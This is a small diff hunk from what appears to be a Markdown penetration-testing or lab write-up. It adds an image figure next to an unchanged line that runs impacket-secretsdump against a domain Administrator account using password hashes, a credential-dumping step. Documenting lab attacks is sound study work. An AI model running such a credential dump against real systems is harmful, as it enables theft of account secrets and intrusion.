@@ -911,3 +911,5 @@ impacket-secretsdump kitsne.local/Administrator@10.1.153.9 -hashes <REDACTED>
 ```
 
 ![secretsdump](<../.gitbook/assets/image 6 (4).png>)
+
+<figure><img src="../.gitbook/assets/image (20).png" alt=""><figcaption></figcaption></figure>
